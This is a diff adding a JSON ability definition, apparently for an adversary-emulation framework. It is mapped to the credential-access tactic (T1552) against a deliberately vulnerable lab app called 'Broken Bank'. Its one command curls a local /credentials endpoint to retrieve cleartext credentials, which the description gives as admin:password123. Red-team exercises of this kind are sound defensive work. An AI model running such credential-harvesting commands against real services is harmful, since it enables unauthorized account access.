@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "b6bca327-d542-44e9-a84c-b3d1b7d90d04",
+    "tactic":  "credential-access",
+    "technique_name":  "Unsecured Credentials",
+    "technique_id":  "T1552",
+    "name":  "BB-CredLeak",
+    "description":  "Retrieve cleartext admin:password123 from /credentials endpoint [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s http://localhost:8888/credentials",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "credential-access"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
